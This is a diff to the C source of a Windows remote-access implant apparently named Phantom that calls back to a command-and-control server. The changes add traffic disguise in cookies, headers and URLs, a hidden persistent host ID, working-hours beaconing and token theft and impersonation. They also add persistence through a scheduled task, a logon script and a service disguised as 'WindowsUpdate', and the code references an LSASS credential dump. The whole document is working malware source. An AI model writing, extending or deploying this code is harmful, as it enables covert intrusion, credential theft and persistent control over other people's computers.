@@ -341,18 +341,76 @@ static DWORD WrapForHTTP(PBYTE pEnvelope, DWORD dwEnvLen, PCHAR pJsonOutput, DWO
 }
 
 // =============================================
+// Stable implant identifier persisted under %TEMP%\.ph-implant.id
+// Used by the server to merge re-registrations of the same host instead of
+// creating duplicate agent entries.
+// =============================================
+static CHAR g_szImplantID[40] = { 0 };
+
+static PCHAR GetImplantID(VOID) {
+    if (g_szImplantID[0] != '\0') return g_szImplantID;
+
+    CHAR szPath[MAX_PATH] = { 0 };
+    CHAR szTemp[MAX_PATH] = { 0 };
+    if (GetTempPathA(MAX_PATH, szTemp))
+        sprintf(szPath, "%s.ph-implant.id", szTemp);
+
+    if (szPath[0] != '\0') {
+        HANDLE hFile = CreateFileA(szPath, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                                   NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (hFile != INVALID_HANDLE_VALUE) {
+            CHAR szBuf[64] = { 0 };
+            DWORD dwRead = 0;
+            if (ReadFile(hFile, szBuf, sizeof(szBuf) - 1, &dwRead, NULL) && dwRead > 0) {
+                while (dwRead > 0 && (szBuf[dwRead - 1] == '\r' || szBuf[dwRead - 1] == '\n' ||
+                                      szBuf[dwRead - 1] == ' '))
+                    szBuf[--dwRead] = '\0';
+                if (dwRead >= 8 && dwRead < sizeof(g_szImplantID)) {
+                    memcpy(g_szImplantID, szBuf, dwRead + 1);
+                    CloseHandle(hFile);
+                    return g_szImplantID;
+                }
+            }
+            CloseHandle(hFile);
+        }
+    }
+
+    BYTE bRand[16] = { 0 };
+    if (BCryptGenRandom(NULL, bRand, sizeof(bRand), BCRYPT_USE_SYSTEM_PREFERRED_RNG) != 0)
+        return g_szImplantID;
+
+    static const CHAR hex[] = "0123456789abcdef";
+    for (int i = 0; i < 16; i++) {
+        g_szImplantID[i * 2]     = hex[(bRand[i] >> 4) & 0xF];
+        g_szImplantID[i * 2 + 1] = hex[bRand[i] & 0xF];
+    }
+    g_szImplantID[32] = '\0';
+
+    if (szPath[0] != '\0') {
+        HANDLE hOut = CreateFileA(szPath, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS,
+                                  FILE_ATTRIBUTE_HIDDEN, NULL);
+        if (hOut != INVALID_HANDLE_VALUE) {
+            DWORD dwWritten = 0;
+            WriteFile(hOut, g_szImplantID, 32, &dwWritten, NULL);
+            CloseHandle(hOut);
+        }
+    }
+    return g_szImplantID;
+}
+
+// =============================================
 // Minimal msgpack encoder for registration
 // Encodes a flat map of string keys → string values
 // =============================================
 static DWORD MsgpackEncodeRegistration(
     PCHAR szHostname, PCHAR szUsername, PCHAR szOS, PCHAR szArch,
-    DWORD dwPID, PCHAR szProcessName, PCHAR szInternalIP,
+    DWORD dwPID, PCHAR szProcessName, PCHAR szInternalIP, PCHAR szImplantID,
     PBYTE pOutput, DWORD dwOutputSize) {
 
     DWORD offset = 0;
 
-    // fixmap with 7 entries: 0x87
-    pOutput[offset++] = 0x80 | 7;
+    // fixmap with 8 entries: 0x88
+    pOutput[offset++] = 0x80 | 8;
 
     // Helper macro: write fixstr key + fixstr value
     #define MSGPACK_STR(key, val) do { \
@@ -399,6 +457,7 @@ static DWORD MsgpackEncodeRegistration(
 
     MSGPACK_ENC_STR(g_EncProcessName, ENC_PROCESS_NAME_LEN, szProcessName);
     MSGPACK_ENC_STR(g_EncInternalIp, ENC_INTERNAL_IP_LEN, szInternalIP);
+    MSGPACK_ENC_STR(g_EncImplantId, ENC_IMPLANT_ID_LEN, szImplantID);
     #undef MSGPACK_ENC_STR
 
     #undef MSGPACK_STR
@@ -495,24 +554,80 @@ static BOOL TransportFailover(VOID) {
     return FALSE;
 }
 
+// URL-safe base64 (no padding) for profile data transforms
+static DWORD Base64UrlEncode(PBYTE pIn, DWORD dwInLen, PCHAR pOut, DWORD dwOutSize) {
+    if (!Base64Encode(pIn, dwInLen, pOut, dwOutSize)) return 0;
+    DWORD n = (DWORD)strlen(pOut);
+    while (n > 0 && pOut[n - 1] == '=')
+        pOut[--n] = '\0';
+    for (DWORD i = 0; i < n; i++) {
+        if (pOut[i] == '+') pOut[i] = '-';
+        else if (pOut[i] == '/') pOut[i] = '_';
+    }
+    return n;
+}
+
 // =============================================
 // HTTP POST to server (single attempt, current endpoint)
+// Applies the profile's client data transform (body / cookie / header / uri).
 // =============================================
 static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppResponse, DWORD* pdwResponseLen) {
 
     HINTERNET hRequest = NULL;
     BOOL bRet = FALSE;
+    PBYTE pSendBody = pBody;
+    DWORD dwSendLen = dwBodyLen;
+    PCHAR pTransformBuf = NULL;
+    PCHAR pExtraHeader = NULL;
+    WCHAR* pwszExtra = NULL;
+    CHAR szPathBuf[512] = { 0 };
+    strncpy(szPathBuf, szPath, sizeof(szPathBuf) - 1);
+
+#if defined(PROFILE_DATA_TRANSFORM) && (PROFILE_DATA_TRANSFORM != 0)
+    {
+        const CHAR* szParam = "sess";
+#ifdef PROFILE_PARAM_NAME
+        szParam = PROFILE_PARAM_NAME;
+#endif
+        DWORD dwEncSize = (dwBodyLen * 4 / 3) + 16;
+#if PROFILE_DATA_TRANSFORM == 3
+        if (dwEncSize > 350) return FALSE; // query-string transform has URL length limits
+#endif
+        pTransformBuf = (PCHAR)HeapAlloc(GetProcessHeap(), 0, dwEncSize);
+        if (!pTransformBuf) return FALSE;
+        if (!Base64UrlEncode(pBody, dwBodyLen, pTransformBuf, dwEncSize)) {
+            HeapFree(GetProcessHeap(), 0, pTransformBuf);
+            return FALSE;
+        }
+        DWORD dwEncLen = (DWORD)strlen(pTransformBuf);
+#if PROFILE_DATA_TRANSFORM == 1
+        pExtraHeader = (PCHAR)HeapAlloc(GetProcessHeap(), 0, strlen(szParam) + dwEncLen + 16);
+        if (!pExtraHeader) { HeapFree(GetProcessHeap(), 0, pTransformBuf); return FALSE; }
+        sprintf(pExtraHeader, "Cookie: %s=%s", szParam, pTransformBuf);
+        pSendBody = NULL; dwSendLen = 0;
+#elif PROFILE_DATA_TRANSFORM == 2
+        pExtraHeader = (PCHAR)HeapAlloc(GetProcessHeap(), 0, strlen(szParam) + dwEncLen + 16);
+        if (!pExtraHeader) { HeapFree(GetProcessHeap(), 0, pTransformBuf); return FALSE; }
+        sprintf(pExtraHeader, "%s: %s", szParam, pTransformBuf);
+        pSendBody = NULL; dwSendLen = 0;
+#elif PROFILE_DATA_TRANSFORM == 3
+        sprintf(szPathBuf + strlen(szPathBuf), "%s%s=%s",
+                strchr(szPathBuf, '?') ? "&" : "?", szParam, pTransformBuf);
+        pSendBody = NULL; dwSendLen = 0;
+#endif
+    }
+#endif
 
     // Convert path to wide string
-    WCHAR wszPath[256] = { 0 };
-    MultiByteToWideChar(CP_UTF8, 0, szPath, -1, wszPath, 256);
+    WCHAR wszPath[1024] = { 0 };
+    MultiByteToWideChar(CP_UTF8, 0, szPathBuf, -1, wszPath, 1024);
 
     // Pick User-Agent (decrypt profile override if generated, else rotate defaults)
     WCHAR wszUA[512] = { 0 };
 #ifdef PROFILE_USER_AGENT_LEN
     CHAR szProfileUA[PROFILE_USER_AGENT_LEN + 1];
     memcpy(szProfileUA, g_EncProfileUA, PROFILE_USER_AGENT_LEN + 1);
-    DecryptString(szProfileUA, PROFILE_USER_AGENT_LEN);
+    DecryptProfileString(szProfileUA, PROFILE_USER_AGENT_LEN);
     MultiByteToWideChar(CP_UTF8, 0, szProfileUA, -1, wszUA, 512);
     ZeroString(szProfileUA, PROFILE_USER_AGENT_LEN);
 #elif defined(PROFILE_USER_AGENT)
@@ -525,7 +640,7 @@ static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRe
     DWORD dwReqFlags = g_bUseHTTPS ? WINHTTP_FLAG_SECURE : 0;
     hRequest = WinHttpOpenRequest(g_hConnect, L"POST", wszPath, NULL, WINHTTP_NO_REFERER,
                                   WINHTTP_DEFAULT_ACCEPT_TYPES, dwReqFlags);
-    if (!hRequest) return FALSE;
+    if (!hRequest) goto _Done;
 
     // Ignore certificate errors for HTTPS (self-signed C2 certs)
     if (g_bUseHTTPS) {
@@ -548,8 +663,16 @@ static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRe
     wsprintfW(wszUAHeader, L"User-Agent: %s", wszUA);
     WinHttpAddRequestHeaders(hRequest, wszUAHeader, -1, WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
 
+    if (pExtraHeader) {
+        DWORD dwExtraLen = (DWORD)strlen(pExtraHeader);
+        pwszExtra = (WCHAR*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, (dwExtraLen + 2) * sizeof(WCHAR));
+        if (!pwszExtra) goto _Done;
+        MultiByteToWideChar(CP_UTF8, 0, pExtraHeader, -1, pwszExtra, dwExtraLen + 2);
+        WinHttpAddRequestHeaders(hRequest, pwszExtra, -1, WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
+    }
+
     // Send request
-    if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, pBody, dwBodyLen, dwBodyLen, 0))
+    if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, pSendBody, dwSendLen, dwSendLen, 0))
         goto _Done;
 
     if (!WinHttpReceiveResponse(hRequest, NULL))
@@ -592,6 +715,9 @@ _Done:
     if (hRequest) WinHttpCloseHandle(hRequest);
     ZeroMemory(wszUA, sizeof(wszUA));
     ZeroMemory(wszUAHeader, sizeof(wszUAHeader));
+    if (pwszExtra) HeapFree(GetProcessHeap(), 0, pwszExtra);
+    if (pExtraHeader) { SecureZeroMemory(pExtraHeader, strlen(pExtraHeader)); HeapFree(GetProcessHeap(), 0, pExtraHeader); }
+    if (pTransformBuf) { SecureZeroMemory(pTransformBuf, strlen(pTransformBuf)); HeapFree(GetProcessHeap(), 0, pTransformBuf); }
     return bRet;
 }
 
@@ -660,7 +786,7 @@ VOID TransportSetServerURL(PIMPLANT_CONFIG pConfig) {
     if (dwLen >= sizeof(pConfig->szServerURL))
         dwLen = sizeof(pConfig->szServerURL) - 1;
     memcpy(pConfig->szServerURL, g_EncC2URL, dwLen);
-    DecryptString(pConfig->szServerURL, dwLen);
+    DecryptProfileString(pConfig->szServerURL, dwLen);
     pConfig->szServerURL[dwLen] = '\0';
 #else
     snprintf(pConfig->szServerURL, sizeof(pConfig->szServerURL), "%s%s%s",
@@ -705,6 +831,29 @@ BOOL TransportInit(PIMPLANT_CONFIG pConfig) {
 }
 
 // =============================================
+// Pick a random URI from a profile-generated XOR/NUL-separated list,
+// decrypt it into pOut and return it.
+// =============================================
+static PCHAR PickProfileURI(const CHAR* pEncList, DWORD dwCount, PCHAR pOut, DWORD dwOutSize) {
+    if (!pEncList || dwCount == 0 || !pOut || dwOutSize == 0) return NULL;
+
+    DWORD dwPick = (GetTickCount() ^ (DWORD)(ULONG_PTR)pEncList ^ (GetCurrentProcessId() << 4)) % dwCount;
+    const CHAR* p = pEncList;
+    for (DWORD i = 0; i < dwPick; i++) {
+        while (*p) p++;
+        p++;
+    }
+    DWORD dwLen = 0;
+    while (p[dwLen] && dwLen + 1 < dwOutSize) dwLen++;
+    if (dwLen == 0) return NULL;
+
+    memcpy(pOut, p, dwLen);
+    pOut[dwLen] = '\0';
+    DecryptProfileString(pOut, dwLen);
+    return pOut;
+}
+
+// =============================================
 // TransportRegister - RSA key exchange + registration
 // =============================================
 BOOL TransportRegister(PSESSION pSession) {
@@ -724,29 +873,45 @@ BOOL TransportRegister(PSESSION pSession) {
     // 4. Msgpack serialize registration
     BYTE bMsgpack[2048] = { 0 };
     DWORD dwMsgpackLen = MsgpackEncodeRegistration(szHostname, szUsername, szOS, szArch,
-                                                    dwPID, szProcessName, szIP,
+                                                    dwPID, szProcessName, szIP, GetImplantID(),
                                                     bMsgpack, sizeof(bMsgpack));
 
-    // 5. Build blob: [32-byte AES key][msgpack payload]
-    DWORD dwBlobLen = AES_KEY_SIZE + dwMsgpackLen;
+    // 5. Hybrid key exchange: RSA-OAEP encrypt the 32-byte session key,
+    //    AES-256-GCM encrypt the registration payload under that key.
+    //    Wire format: [2-byte big-endian rsaLen][rsaBlob][aesBlob]
+    PBYTE pRsaBlob = NULL;
+    DWORD dwRsaLen = 0;
+    if (!RsaOaepEncrypt(g_Config.bServerPubKey, g_Config.dwServerPubKeyLen,
+                        pSession->bSessionKey, AES_KEY_SIZE, &pRsaBlob, &dwRsaLen))
+        return FALSE;
+
+    PBYTE pAesBlob = NULL;
+    DWORD dwAesLen = 0;
+    if (!AesGcmEncrypt(pSession->bSessionKey, bMsgpack, dwMsgpackLen, &pAesBlob, &dwAesLen)) {
+        HeapFree(GetProcessHeap(), 0, pRsaBlob);
+        return FALSE;
+    }
+
+    DWORD dwBlobLen = 2 + dwRsaLen + dwAesLen;
     PBYTE pBlob = (PBYTE)HeapAlloc(GetProcessHeap(), 0, dwBlobLen);
-    memcpy(pBlob, pSession->bSessionKey, AES_KEY_SIZE);
-    memcpy(pBlob + AES_KEY_SIZE, bMsgpack, dwMsgpackLen);
+    if (!pBlob) {
+        HeapFree(GetProcessHeap(), 0, pRsaBlob);
+        HeapFree(GetProcessHeap(), 0, pAesBlob);
+        return FALSE;
+    }
+    pBlob[0] = (BYTE)((dwRsaLen >> 8) & 0xFF);
+    pBlob[1] = (BYTE)(dwRsaLen & 0xFF);
+    memcpy(pBlob + 2, pRsaBlob, dwRsaLen);
+    memcpy(pBlob + 2 + dwRsaLen, pAesBlob, dwAesLen);
+    HeapFree(GetProcessHeap(), 0, pRsaBlob);
+    HeapFree(GetProcessHeap(), 0, pAesBlob);
 
-    // 6. RSA-OAEP encrypt blob with server's public key
-    PBYTE pEncrypted = NULL;
-    DWORD dwEncryptedLen = 0;
-    BOOL bResult = RsaOaepEncrypt(g_Config.bServerPubKey, g_Config.dwServerPubKeyLen,
-                                   pBlob, dwBlobLen, &pEncrypted, &dwEncryptedLen);
-    HeapFree(GetProcessHeap(), 0, pBlob);
-    if (!bResult) return FALSE;
-
-    // 7. Build envelope
+    // 6. Build envelope
     BYTE bEnvelope[4096] = { 0 };
     BYTE bEmptyKeyID[SESSION_KEYID_SIZE] = { 0 };
     DWORD dwEnvLen = BuildEnvelope(PHANTOM_PROTOCOL_VERSION, MSG_REGISTER_REQUEST,
-                                    bEmptyKeyID, pEncrypted, dwEncryptedLen, bEnvelope);
-    HeapFree(GetProcessHeap(), 0, pEncrypted);
+                                    bEmptyKeyID, pBlob, dwBlobLen, bEnvelope);
+    HeapFree(GetProcessHeap(), 0, pBlob);
 
     // 8. Wrap in JSON
     CHAR szJson[16384] = { 0 };
@@ -756,10 +921,17 @@ BOOL TransportRegister(PSESSION pSession) {
     // 9. POST to /api/v1/auth (decrypted at runtime)
     PBYTE pResponse = NULL;
     DWORD dwResponseLen = 0;
-    CHAR szRegURI[32]; memcpy(szRegURI, g_EncRegisterURI, ENC_REGISTER_URI_LEN + 1);
-    DecryptString(szRegURI, ENC_REGISTER_URI_LEN);
-    BOOL bPostOk = HttpPost(szRegURI, (PBYTE)szJson, dwJsonLen, &pResponse, &dwResponseLen);
-    ZeroString(szRegURI, ENC_REGISTER_URI_LEN);
+    CHAR szRegURI[128] = { 0 };
+    BOOL bPostOk = FALSE;
+#ifdef PROFILE_REGISTER_URI_COUNT
+    if (PickProfileURI(g_EncRegisterURIList, PROFILE_REGISTER_URI_COUNT, szRegURI, sizeof(szRegURI)))
+        bPostOk = HttpPost(szRegURI, (PBYTE)szJson, dwJsonLen, &pResponse, &dwResponseLen);
+#else
+    memcpy(szRegURI, g_EncRegisterURI, ENC_REGISTER_URI_LEN + 1);
+    DecryptProfileString(szRegURI, ENC_REGISTER_URI_LEN);
+    bPostOk = HttpPost(szRegURI, (PBYTE)szJson, dwJsonLen, &pResponse, &dwResponseLen);
+#endif
+    ZeroString(szRegURI, sizeof(szRegURI) - 1);
     if (!bPostOk) return FALSE;
 
     // 10. Parse response: JSON → base64 → envelope → AES-GCM decrypt → msgpack
@@ -943,10 +1115,17 @@ BOOL TransportCheckIn(PSESSION pSession, PC2_RESULT pResults, DWORD dwResultCoun
     // 6. POST to /api/v1/status
     PBYTE pResponse = NULL;
     DWORD dwResponseLen = 0;
-    CHAR szChkURI[32]; memcpy(szChkURI, g_EncCheckInURI, ENC_CHECKIN_URI_LEN + 1);
-    DecryptString(szChkURI, ENC_CHECKIN_URI_LEN);
-    BOOL bChkOk = HttpPost(szChkURI, (PBYTE)pJson, (DWORD)strlen(pJson), &pResponse, &dwResponseLen);
-    ZeroString(szChkURI, ENC_CHECKIN_URI_LEN);
+    CHAR szChkURI[128] = { 0 };
+    BOOL bChkOk = FALSE;
+#ifdef PROFILE_CHECKIN_URI_COUNT
+    if (PickProfileURI(g_EncCheckInURIList, PROFILE_CHECKIN_URI_COUNT, szChkURI, sizeof(szChkURI)))
+        bChkOk = HttpPost(szChkURI, (PBYTE)pJson, (DWORD)strlen(pJson), &pResponse, &dwResponseLen);
+#else
+    memcpy(szChkURI, g_EncCheckInURI, ENC_CHECKIN_URI_LEN + 1);
+    DecryptProfileString(szChkURI, ENC_CHECKIN_URI_LEN);
+    bChkOk = HttpPost(szChkURI, (PBYTE)pJson, (DWORD)strlen(pJson), &pResponse, &dwResponseLen);
+#endif
+    ZeroString(szChkURI, sizeof(szChkURI) - 1);
     HeapFree(GetProcessHeap(), 0, pJson);
     if (!bChkOk) return FALSE;
 
@@ -1049,6 +1228,43 @@ static BOOL KillDateExpired(PCHAR szKillDate) {
 }
 
 // =============================================
+// Working hours check ("HH:MM-HH:MM", local time, overnight supported)
+// =============================================
+static BOOL WorkingTimeAllows(PCHAR szWindow) {
+    if (!szWindow || szWindow[0] == '\0') return TRUE;
+    int sh = 0, sm = 0, eh = 0, em = 0;
+    if (sscanf(szWindow, "%d:%d-%d:%d", &sh, &sm, &eh, &em) != 4) return TRUE;
+    SYSTEMTIME st; GetLocalTime(&st);
+    int now = st.wHour * 60 + st.wMinute;
+    int start = sh * 60 + sm, end = eh * 60 + em;
+    if (start <= end) return now >= start && now <= end;
+    return now >= start || now <= end; // overnight window
+}
+
+// =============================================
+// Token helpers (TASK_TOKEN)
+// =============================================
+static HANDLE g_hImpersonationToken = NULL;
+
+static BOOL GetTokenUserString(HANDLE hToken, PCHAR pOut, DWORD dwOutSize) {
+    BYTE buf[512] = { 0 };
+    DWORD len = 0;
+    if (!hToken) return FALSE;
+    if (!GetTokenInformation(hToken, TokenUser, buf, sizeof(buf), &len)) return FALSE;
+    TOKEN_USER* ptu = (TOKEN_USER*)buf;
+    CHAR name[128] = { 0 }, domain[128] = { 0 };
+    DWORD cchName = sizeof(name), cchDomain = sizeof(domain);
+    SID_NAME_USE use;
+    if (!LookupAccountSidA(NULL, ptu->User.Sid, name, &cchName, domain, &cchDomain, &use))
+        return FALSE;
+    if (domain[0])
+        snprintf(pOut, dwOutSize, "%s\\%s", domain, name);
+    else
+        snprintf(pOut, dwOutSize, "%s", name);
+    return TRUE;
+}
+
+// =============================================
 // ImplantMain - Main agent loop
 // =============================================
 VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
@@ -1073,6 +1289,15 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
 
     if (!TransportInit(pConfig)) return;
 
+    // Hold registration while outside the configured working-hours window
+    while (!WorkingTimeAllows(pConfig->szWorkingTime)) {
+        if (KillDateExpired(pConfig->szKillDate)) {
+            TransportCleanup();
+            return;
+        }
+        MaskedSleep(60000);
+    }
+
     // Register, retrying with jittered sleep across endpoints until reachable
     while (!TransportRegister(&session)) {
         if (KillDateExpired(pConfig->szKillDate)) {
@@ -1092,6 +1317,12 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
 
         // Check kill date
         if (KillDateExpired(pConfig->szKillDate)) break;
+
+        // Respect configured working hours: off-hours -> sleep and retry
+        if (!WorkingTimeAllows(pConfig->szWorkingTime)) {
+            MaskedSleep(60000);
+            continue;
+        }
 
         PC2_TASK pTasks = NULL;
         DWORD dwTaskCount = 0;
@@ -1487,6 +1718,96 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
                         break;
                     }
 
+                    // ── TOKEN (steal / impersonate / revert / make / info) ──
+                    case TASK_TOKEN: {
+                        CHAR szOut[640] = { 0 };
+                        const CHAR* szSub = (pTasks[i].dwArgCount > 0)
+                            ? pTasks[i].szArgs[0] : "info";
+
+                        if (strcmp(szSub, "steal") == 0) {
+                            if (pTasks[i].dwArgCount > 1) {
+                                DWORD dwPid = (DWORD)atoi(pTasks[i].szArgs[1]);
+                                HANDLE hProc = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, dwPid);
+                                HANDLE hTok = NULL;
+                                if (hProc && OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_QUERY, &hTok)) {
+                                    if (g_hImpersonationToken) CloseHandle(g_hImpersonationToken);
+                                    g_hImpersonationToken = NULL;
+                                    if (DuplicateTokenEx(hTok, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation,
+                                                         TokenImpersonation, &g_hImpersonationToken)) {
+                                        CHAR szUser[256] = { 0 };
+                                        GetTokenUserString(g_hImpersonationToken, szUser, sizeof(szUser));
+                                        snprintf(szOut, sizeof(szOut),
+                                            "[+] Stolen token from PID %lu (%s)\n"
+                                            "[*] Use 'token impersonate' to activate", dwPid, szUser);
+                                    } else {
+                                        snprintf(szOut, sizeof(szOut), "[-] DuplicateTokenEx failed (%lu)", GetLastError());
+                                    }
+                                    CloseHandle(hTok);
+                                } else {
+                                    snprintf(szOut, sizeof(szOut), "[-] OpenProcess/OpenProcessToken failed (%lu)", GetLastError());
+                                }
+                                if (hProc) CloseHandle(hProc);
+                            } else {
+                                strcpy(szOut, "Usage: token steal <pid>");
+                            }
+                        } else if (strcmp(szSub, "impersonate") == 0 || strcmp(szSub, "use") == 0) {
+                            if (g_hImpersonationToken && ImpersonateLoggedOnUser(g_hImpersonationToken)) {
+                                CHAR szUser[256] = { 0 };
+                                GetTokenUserString(g_hImpersonationToken, szUser, sizeof(szUser));
+                                snprintf(szOut, sizeof(szOut), "[+] Impersonating %s", szUser);
+                            } else {
+                                snprintf(szOut, sizeof(szOut),
+                                    "[-] Impersonation failed (%lu) — steal or make a token first", GetLastError());
+                            }
+                        } else if (strcmp(szSub, "revert") == 0) {
+                            RevertToSelf();
+                            strcpy(szOut, "[+] Reverted to self");
+                        } else if (strcmp(szSub, "make") == 0 && pTasks[i].dwArgCount > 3) {
+                            // token make <domain> <user> <password>
+                            HANDLE hTok = NULL;
+                            if (LogonUserA(pTasks[i].szArgs[2], pTasks[i].szArgs[1], pTasks[i].szArgs[3],
+                                           LOGON32_LOGON_INTERACTIVE, LOGON32_PROVIDER_DEFAULT, &hTok)) {
+                                HANDLE hDup = NULL;
+                                if (DuplicateTokenEx(hTok, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation,
+                                                     TokenImpersonation, &hDup)) {
+                                    if (g_hImpersonationToken) CloseHandle(g_hImpersonationToken);
+                                    g_hImpersonationToken = hDup;
+                                    snprintf(szOut, sizeof(szOut),
+                                        "[+] Token created for %s\\%s\n[*] Use 'token impersonate' to activate",
+                                        pTasks[i].szArgs[1], pTasks[i].szArgs[2]);
+                                } else {
+                                    snprintf(szOut, sizeof(szOut), "[-] DuplicateTokenEx failed (%lu)", GetLastError());
+                                }
+                                CloseHandle(hTok);
+                            } else {
+                                snprintf(szOut, sizeof(szOut), "[-] LogonUser failed (%lu)", GetLastError());
+                            }
+                        } else {
+                            HANDLE hTok = NULL;
+                            CHAR szUser[256] = { 0 };
+                            if (!OpenThreadToken(GetCurrentThread(), TOKEN_QUERY, TRUE, &hTok))
+                                OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hTok);
+                            if (hTok) {
+                                GetTokenUserString(hTok, szUser, sizeof(szUser));
+                                CloseHandle(hTok);
+                            }
+                            snprintf(szOut, sizeof(szOut),
+                                "Current user: %s\nStored token: %s\n"
+                                "Usage: token steal <pid> | impersonate | revert | make <domain> <user> <pass> | info",
+                                szUser[0] ? szUser : "unknown",
+                                g_hImpersonationToken ? "yes" : "no");
+                        }
+
+                        DWORD mlen = (DWORD)strlen(szOut);
+                        res->pOutput = (PBYTE)HeapAlloc(GetProcessHeap(), 0, mlen + 1);
+                        if (res->pOutput) {
+                            memcpy(res->pOutput, szOut, mlen);
+                            res->dwOutputLen = mlen;
+                        }
+                        dwResultCount++;
+                        break;
+                    }
+
                     // ── CREDS (LSASS dump: handle dup + fork + MiniDump) ──
                     case TASK_CREDS: {
                         DWORD dwPid = 0;
@@ -1552,6 +1873,58 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
                             if (CopyFileA(szExe, szDest, FALSE)) {
                                 bOk = TRUE;
                                 sprintf(szMsg, "[+] Copied to startup folder:\n    %s", szDest);
+                            }
+                        } else if (strcmp(szMethod, "schtask") == 0 || strcmp(szMethod, "scheduled") == 0) {
+                            CHAR szCmd[MAX_PATH * 2 + 160] = { 0 };
+                            sprintf(szCmd, "schtasks.exe /Create /F /SC ONLOGON /RL LIMITED "
+                                    "/TN \"WindowsUpdateTask\" /TR \"\\\"%s\\\"\"", szExe);
+                            STARTUPINFOA psi = { .cb = sizeof(STARTUPINFOA) };
+                            psi.dwFlags = STARTF_USESHOWWINDOW;
+                            psi.wShowWindow = SW_HIDE;
+                            PROCESS_INFORMATION ppi = { 0 };
+                            if (CreateProcessA(NULL, szCmd, NULL, NULL, FALSE, CREATE_NO_WINDOW,
+                                               NULL, NULL, &psi, &ppi)) {
+                                WaitForSingleObject(ppi.hProcess, 15000);
+                                DWORD dwExit = 1;
+                                GetExitCodeProcess(ppi.hProcess, &dwExit);
+                                CloseHandle(ppi.hProcess);
+                                CloseHandle(ppi.hThread);
+                                if (dwExit == 0) {
+                                    bOk = TRUE;
+                                    sprintf(szMsg, "[+] Scheduled task 'WindowsUpdateTask' created (ONLOGON):\n    %s", szExe);
+                                }
+                            }
+                        } else if (strcmp(szMethod, "logonscript") == 0) {
+                            HKEY hKey;
+                            if (RegOpenKeyExA(HKEY_CURRENT_USER, "Environment", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+                                if (RegSetValueExA(hKey, "UserInitMprLogonScript", 0, REG_SZ,
+                                                   (BYTE*)szExe, (DWORD)strlen(szExe) + 1) == ERROR_SUCCESS) {
+                                    bOk = TRUE;
+                                    sprintf(szMsg, "[+] Logon script persistence set:\n"
+                                            "    HKCU\\Environment\\UserInitMprLogonScript = %s", szExe);
+                                }
+                                RegCloseKey(hKey);
+                            }
+                        } else if (strcmp(szMethod, "service") == 0) {
+                            // sc.exe create WindowsUpdateSvc binPath= "\"<exe>\"" start= auto
+                            CHAR szCmd[MAX_PATH * 2 + 200] = { 0 };
+                            sprintf(szCmd, "sc.exe create WindowsUpdateSvc binPath= \"\\\"%s\\\"\" start= auto", szExe);
+                            STARTUPINFOA psi = { .cb = sizeof(STARTUPINFOA) };
+                            psi.dwFlags = STARTF_USESHOWWINDOW;
+                            psi.wShowWindow = SW_HIDE;
+                            PROCESS_INFORMATION ppi = { 0 };
+                            if (CreateProcessA(NULL, szCmd, NULL, NULL, FALSE, CREATE_NO_WINDOW,
+                                               NULL, NULL, &psi, &ppi)) {
+                                WaitForSingleObject(ppi.hProcess, 15000);
+                                DWORD dwExit = 1;
+                                GetExitCodeProcess(ppi.hProcess, &dwExit);
+                                CloseHandle(ppi.hProcess);
+                                CloseHandle(ppi.hThread);
+                                if (dwExit == 0) {
+                                    bOk = TRUE;
+                                    sprintf(szMsg, "[+] Windows service 'WindowsUpdateSvc' created (auto-start):\n    %s\n"
+                                            "[*] Requires administrator rights to start", szExe);
+                                }
                             }
                         }
 
